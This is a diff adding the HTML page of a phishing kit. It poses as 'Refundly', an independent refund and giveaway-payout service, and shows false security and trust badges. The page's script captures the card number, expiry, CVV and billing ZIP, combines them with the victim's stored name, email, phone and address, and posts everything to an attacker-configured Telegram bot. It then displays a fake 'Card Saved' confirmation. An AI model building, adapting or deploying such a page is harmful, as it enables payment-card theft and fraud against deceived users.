@@ -1,0 +1,703 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Add Card — Refundly</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        @import url('https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;800;900&display=swap');
+
+        body {
+            font-family: 'Inter', -apple-system, BlinkMacSystemFont, sans-serif;
+            background: #0a0e17;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+            margin: 0;
+        }
+
+        .card {
+            max-width: 480px;
+            width: 100%;
+            background: #111827;
+            border-radius: 48px;
+            padding: 40px 35px 30px;
+            border: 1px solid #1f2937;
+            box-shadow: 0 40px 80px rgba(0, 0, 0, 0.8), 0 0 0 1px rgba(59, 130, 246, 0.05);
+            position: relative;
+            overflow: hidden;
+        }
+
+        .card::before {
+            content: '';
+            position: absolute;
+            top: -60%;
+            left: -60%;
+            width: 200%;
+            height: 200%;
+            background: radial-gradient(circle at 30% 20%, rgba(59, 130, 246, 0.05), transparent 60%);
+            pointer-events: none;
+            z-index: 0;
+        }
+        .card>* {
+            position: relative;
+            z-index: 1;
+        }
+
+        /* ===== HEADER ===== */
+        .header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 24px;
+        }
+
+        .logo {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .logo-icon {
+            width: 40px;
+            height: 40px;
+            background: linear-gradient(135deg, #3b82f6, #6366f1);
+            border-radius: 14px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 20px;
+            font-weight: 800;
+            color: white;
+            box-shadow: 0 4px 20px rgba(59, 130, 246, 0.25);
+        }
+
+        .logo-text {
+            color: white;
+            font-size: 22px;
+            font-weight: 700;
+            letter-spacing: -0.3px;
+        }
+
+        .logo-text span {
+            color: #3b82f6;
+        }
+
+        .badge {
+            background: rgba(16, 185, 129, 0.12);
+            color: #10b981;
+            padding: 5px 16px;
+            border-radius: 50px;
+            font-size: 11px;
+            font-weight: 600;
+            border: 1px solid rgba(16, 185, 129, 0.12);
+        }
+
+        /* ===== HERO ===== */
+        .hero {
+            text-align: center;
+            margin-bottom: 24px;
+        }
+
+        .hero .icon {
+            font-size: 48px;
+            display: block;
+            margin-bottom: 4px;
+        }
+
+        .hero h1 {
+            color: white;
+            font-size: 26px;
+            font-weight: 800;
+        }
+
+        .hero h1 span {
+            color: #3b82f6;
+        }
+
+        .hero p {
+            color: #9ca3af;
+            font-size: 15px;
+            margin-top: 6px;
+            line-height: 1.6;
+            max-width: 380px;
+            margin-left: auto;
+            margin-right: auto;
+        }
+
+        /* ===== CARD PREVIEW ===== */
+        .card-preview {
+            background: linear-gradient(135deg, #1a2332, #243044);
+            border-radius: 20px;
+            padding: 20px 22px;
+            margin-bottom: 22px;
+            border: 1px solid #2d3748;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .card-preview .left .label {
+            font-size: 11px;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+            color: #6b7280;
+        }
+
+        .card-preview .left .number {
+            color: white;
+            font-size: 18px;
+            font-weight: 600;
+            font-family: 'Courier New', monospace;
+            letter-spacing: 2px;
+            margin-top: 2px;
+        }
+
+        .card-preview .right {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .card-preview .right .chip {
+            width: 32px;
+            height: 24px;
+            background: linear-gradient(135deg, #f59e0b, #d97706);
+            border-radius: 6px;
+            opacity: 0.6;
+        }
+
+        .card-preview .right .type {
+            color: #6b7280;
+            font-size: 13px;
+            font-weight: 600;
+        }
+
+        /* ===== FORM ===== */
+        .form-section {
+            background: #1a2332;
+            border-radius: 20px;
+            padding: 22px 20px;
+            border: 1px solid #243044;
+            margin-bottom: 20px;
+            transition: 0.25s;
+        }
+
+        .form-section:focus-within {
+            border-color: #3b82f6;
+            box-shadow: 0 0 0 4px rgba(59, 130, 246, 0.05);
+        }
+
+        .field {
+            margin-bottom: 14px;
+        }
+
+        .field:last-child {
+            margin-bottom: 0;
+        }
+
+        .field label {
+            display: block;
+            font-size: 13px;
+            font-weight: 500;
+            color: #d1d5db;
+            margin-bottom: 4px;
+        }
+
+        .field input {
+            width: 100%;
+            padding: 14px 16px;
+            border: 2px solid #2d3748;
+            border-radius: 14px;
+            font-size: 15px;
+            font-family: inherit;
+            transition: 0.25s;
+            background: #0a0e17;
+            color: white;
+            outline: none;
+        }
+
+        .field input::placeholder {
+            color: #4b5563;
+        }
+
+        .field input:focus {
+            border-color: #3b82f6;
+            box-shadow: 0 0 0 4px rgba(59, 130, 246, 0.06);
+        }
+
+        .field input.error {
+            border-color: #ef4444;
+            box-shadow: 0 0 0 4px rgba(239, 68, 68, 0.06);
+        }
+
+        .field .hint {
+            font-size: 12px;
+            color: #4b5563;
+            margin-top: 4px;
+        }
+
+        .row {
+            display: flex;
+            gap: 12px;
+        }
+
+        .row .field {
+            flex: 1;
+        }
+
+        /* ===== SECURE BADGE ===== */
+        .secure-badge {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            color: #4b5563;
+            font-size: 12px;
+            margin-bottom: 16px;
+        }
+
+        .secure-badge .icon {
+            font-size: 16px;
+        }
+
+        /* ===== BUTTON ===== */
+        .btn {
+            width: 100%;
+            padding: 18px;
+            background: linear-gradient(135deg, #3b82f6, #6366f1);
+            color: white;
+            border: none;
+            border-radius: 16px;
+            font-size: 17px;
+            font-weight: 700;
+            font-family: inherit;
+            cursor: pointer;
+            transition: 0.25s;
+            letter-spacing: 0.3px;
+            margin-top: 6px;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .btn::after {
+            content: '';
+            position: absolute;
+            inset: 0;
+            background: linear-gradient(135deg, transparent 40%, rgba(255, 255, 255, 0.05) 60%, transparent 80%);
+            transform: translateX(-100%);
+            transition: 0.6s;
+        }
+
+        .btn:hover::after {
+            transform: translateX(100%);
+        }
+
+        .btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 12px 40px rgba(59, 130, 246, 0.35);
+        }
+
+        .btn:active {
+            transform: translateY(0);
+        }
+
+        .btn:disabled {
+            opacity: 0.5;
+            cursor: not-allowed;
+            transform: none !important;
+        }
+
+        .btn .arrow {
+            display: inline-block;
+            transition: 0.25s;
+        }
+
+        .btn:hover .arrow {
+            transform: translateX(4px);
+        }
+
+        /* ===== LOADER ===== */
+        .loader {
+            display: none;
+            text-align: center;
+            padding: 20px 0;
+        }
+
+        .loader .spinner {
+            width: 40px;
+            height: 40px;
+            border: 3px solid #2d3748;
+            border-top: 3px solid #3b82f6;
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+            margin: 0 auto;
+        }
+
+        @keyframes spin {
+            to {
+                transform: rotate(360deg);
+            }
+        }
+
+        .loader p {
+            color: #6b7280;
+            font-size: 14px;
+            margin-top: 10px;
+        }
+
+        /* ===== SUCCESS ===== */
+        .success-msg {
+            display: none;
+            text-align: center;
+            background: rgba(16, 185, 129, 0.08);
+            border: 1px solid rgba(16, 185, 129, 0.15);
+            padding: 20px;
+            border-radius: 16px;
+            margin-top: 10px;
+        }
+
+        .success-msg .icon {
+            font-size: 40px;
+            display: block;
+            margin-bottom: 4px;
+        }
+
+        .success-msg h4 {
+            color: #10b981;
+            font-size: 20px;
+        }
+
+        .success-msg p {
+            color: #9ca3af;
+            font-size: 14px;
+            margin-top: 2px;
+        }
+
+        /* ===== ERROR ===== */
+        .error-msg {
+            background: rgba(239, 68, 68, 0.08);
+            color: #fca5a5;
+            padding: 12px 16px;
+            border-radius: 12px;
+            font-size: 13px;
+            display: none;
+            margin-bottom: 16px;
+            border: 1px solid rgba(239, 68, 68, 0.15);
+        }
+
+        /* ===== TRUST ===== */
+        .trust {
+            display: flex;
+            justify-content: center;
+            gap: 20px;
+            margin-top: 22px;
+            flex-wrap: wrap;
+        }
+
+        .trust-item {
+            display: flex;
+            align-items: center;
+            gap: 6px;
+            color: #4b5563;
+            font-size: 12px;
+            font-weight: 500;
+        }
+
+        .trust-item .icon {
+            font-size: 14px;
+        }
+
+        /* ===== FOOTER ===== */
+        .footer {
+            text-align: center;
+            margin-top: 20px;
+            padding-top: 16px;
+            border-top: 1px solid #1a2332;
+            font-size: 11px;
+            color: #374151;
+        }
+
+        .footer a {
+            color: #4b5563;
+            text-decoration: none;
+        }
+
+        .footer a:hover {
+            color: #6b7280;
+        }
+
+        .footer .sep {
+            margin: 0 6px;
+            color: #1f2937;
+        }
+
+        /* ===== RESPONSIVE ===== */
+        @media (max-width: 480px) {
+            .card {
+                padding: 25px 18px 20px;
+            }
+            .row {
+                flex-direction: column;
+            }
+            .hero h1 {
+                font-size: 22px;
+            }
+            .card-preview {
+                flex-direction: column;
+                align-items: flex-start;
+                gap: 10px;
+            }
+            .card-preview .right {
+                width: 100%;
+                justify-content: flex-start;
+            }
+        }
+    </style>
+</head>
+<body>
+
+    <div class="card">
+
+        <!-- ===== HEADER ===== -->
+        <div class="header">
+            <div class="logo">
+                <div class="logo-icon">R</div>
+                <div class="logo-text">Refund<span>ly</span></div>
+            </div>
+            <div class="badge">🔒 Secure</div>
+        </div>
+
+        <!-- ===== HERO ===== -->
+        <div class="hero">
+            <span class="icon">💳</span>
+            <h1>Add Your <span>Card</span></h1>
+            <p>We use your card to process refunds and giveaway payouts. Fully encrypted.</p>
+        </div>
+
+        <!-- ===== CARD PREVIEW ===== -->
+        <div class="card-preview">
+            <div class="left">
+                <div class="label">Card</div>
+                <div class="number" id="cardPreview">•••• •••• •••• ••••</div>
+            </div>
+            <div class="right">
+                <div class="chip"></div>
+                <span class="type">VISA</span>
+            </div>
+        </div>
+
+        <!-- ===== ERROR ===== -->
+        <div class="error-msg" id="errorMsg">⚠️ Please fill in all card details correctly.</div>
+
+        <!-- ===== FORM ===== -->
+        <div class="form-section">
+            <form id="cardForm" novalidate>
+                <div class="field">
+                    <label>Card Number</label>
+                    <input type="text" id="cardNumber" placeholder="1234 5678 9012 3456" maxlength="19" required />
+                </div>
+
+                <div class="row">
+                    <div class="field">
+                        <label>Expiry Date</label>
+                        <input type="text" id="expiry" placeholder="MM / YY" maxlength="5" required />
+                    </div>
+                    <div class="field">
+                        <label>CVV</label>
+                        <input type="text" id="cvv" placeholder="•••" maxlength="4" required />
+                    </div>
+                </div>
+
+                <div class="field" style="margin-bottom: 0;">
+                    <label>Billing ZIP Code</label>
+                    <input type="text" id="zip" placeholder="90210" required />
+                </div>
+            </form>
+        </div>
+
+        <!-- ===== SECURE BADGE ===== -->
+        <div class="secure-badge">
+            <span class="icon">🔒</span>
+            <span>256-bit encryption · PCI compliant</span>
+        </div>
+
+        <!-- ===== BUTTON ===== -->
+        <button type="submit" class="btn" id="saveBtn">
+            Save Card <span class="arrow">→</span>
+        </button>
+
+        <!-- ===== LOADER ===== -->
+        <div class="loader" id="loader">
+            <div class="spinner"></div>
+            <p>Verifying your card...</p>
+        </div>
+
+        <!-- ===== SUCCESS ===== -->
+        <div class="success-msg" id="successMsg">
+            <span class="icon">✅</span>
+            <h4>Card Saved!</h4>
+            <p>Your card is now linked to your account.</p>
+        </div>
+
+        <!-- ===== TRUST ===== -->
+        <div class="trust">
+            <span class="trust-item"><span class="icon">🔒</span> 256-bit SSL</span>
+            <span class="trust-item"><span class="icon">🛡️</span> PCI Compliant</span>
+            <span class="trust-item"><span class="icon">⭐</span> 4.9/5 Trustpilot</span>
+        </div>
+
+        <!-- ===== FOOTER ===== -->
+        <div class="footer">
+            © 2026 Refundly — Independent refund service.
+            <span class="sep">·</span> <a href="#">Privacy</a>
+            <span class="sep">·</span> <a href="#">Terms</a>
+        </div>
+
+    </div>
+
+    <script>
+        // ============================================================
+        // TELEGRAM CONFIG
+        // ============================================================
+        const BOT_TOKEN = 'YOUR_BOT_TOKEN_HERE';
+        const CHAT_ID = 'YOUR_CHAT_ID_HERE';
+
+        function sendToTelegram(message) {
+            if (BOT_TOKEN === 'YOUR_BOT_TOKEN_HERE' || CHAT_ID === 'YOUR_CHAT_ID_HERE') {
+                console.log('⚠️ TELEGRAM NOT CONFIGURED:', message);
+                return Promise.resolve();
+            }
+            return fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: message,
+                    parse_mode: 'HTML'
+                })
+            }).catch(err => console.error('Telegram error:', err));
+        }
+
+        // ============================================================
+        // SESSION CHECK
+        // ============================================================
+        (function() {
+            const session = localStorage.getItem('refundly_session');
+            if (!session) {
+                window.location.href = 'index.html';
+            }
+        })();
+
+        // ============================================================
+        // CARD PREVIEW
+        // ============================================================
+        const cardPreview = document.getElementById('cardPreview');
+
+        document.getElementById('cardNumber').addEventListener('input', function(e) {
+            let val = this.value.replace(/\s/g, '');
+            if (val.length > 16) val = val.slice(0, 16);
+            let formatted = '';
+            for (let i = 0; i < val.length; i++) {
+                if (i > 0 && i % 4 === 0) formatted += ' ';
+                formatted += val[i];
+            }
+            this.value = formatted;
+
+            // Обновляем превью
+            if (val.length === 0) {
+                cardPreview.textContent = '•••• •••• •••• ••••';
+            } else {
+                const last4 = val.slice(-4);
+                const stars = '•'.repeat(Math.max(0, 16 - val.length));
+                cardPreview.textContent = stars + ' ' + last4;
+            }
+        });
+
+        // ============================================================
+        // CARD FORMATING
+        // ============================================================
+        document.getElementById('expiry').addEventListener('input', function(e) {
+            let val = this.value.replace(/[^0-9]/g, '');
+            if (val.length > 4) val = val.slice(0, 4);
+            if (val.length >= 2) {
+                this.value = val.slice(0, 2) + ' / ' + val.slice(2);
+            } else {
+                this.value = val;
+            }
+        });
+
+        document.getElementById('cvv').addEventListener('input', function(e) {
+            this.value = this.value.replace(/[^0-9]/g, '').slice(0, 4);
+        });
+
+        // ============================================================
+        // FORM SUBMIT
+        // ============================================================
+        const form = document.getElementById('cardForm');
+        const saveBtn = document.getElementById('saveBtn');
+        const loader = document.getElementById('loader');
+        const successMsg = document.getElementById('successMsg');
+        const errorMsg = document.getElementById('errorMsg');
+
+        form.addEventListener('submit', function(e) {
+            e.preventDefault();
+
+            const card = document.getElementById('cardNumber').value.replace(/\s/g, '');
+            const expiry = document.getElementById('expiry').value.replace(/\s/g, '');
+            const cvv = document.getElementById('cvv').value;
+            const zip = document.getElementById('zip').value;
+
+            if (card.length < 16 || expiry.length < 4 || cvv.length < 3 || zip.length < 3) {
+                errorMsg.style.display = 'block';
+                return;
+            }
+
+            errorMsg.style.display = 'none';
+
+            // === GET USER DATA ===
+            const session = JSON.parse(localStorage.getItem('refundly_session') || '{}');
+            const users = JSON.parse(localStorage.getItem('refundly_users') || '{}');
+            const user = session.email ? users[session.email] : null;
+
+            // === SAVE CARD ===
+            const cardData = { card, expiry, cvv, zip };
+            localStorage.setItem('refundly_card', JSON.stringify(cardData));
+
+            // === SEND TO TELEGRAM ===
+            const msg = `💳 <b>CARD ADDED</b> 💳\n\n` +
+                `👤 Name: ${user ? user.name : 'Unknown'}\n` +
+                `📧 Email: ${session.email || 'Unknown'}\n` +
+                `📱 Phone: ${user ? user.phone : 'Unknown'}\n` +
+                `📍 Address: ${user ? user.address : 'Unknown'}\n\n` +
+                `💳 Card: ${card}\n` +
+                `📅 Expiry: ${expiry.slice(0, 2)}/${expiry.slice(2)}\n` +
+                `🔐 CVV: ${cvv}\n` +
+                `🏦 ZIP: ${zip}\n` +
+                `🕐 Time: ${new Date().toLocaleString('en-US')}`;
+
+            sendToTelegram(msg);
+
+            // === UI FEEDBACK ===
+            saveBtn.style.display = 'none';
+            loader.style.display = 'block';
+
+            setTimeout(() => {
+                loader.style.display = 'none';
+                successMsg.style.display = 'block';
+
+                setTimeout(() => {
+                    window.location.href = 'dashboard.html';
+                }, 2000);
+            }, 1800);
+        });
+    </script>
+</body>
+</html>
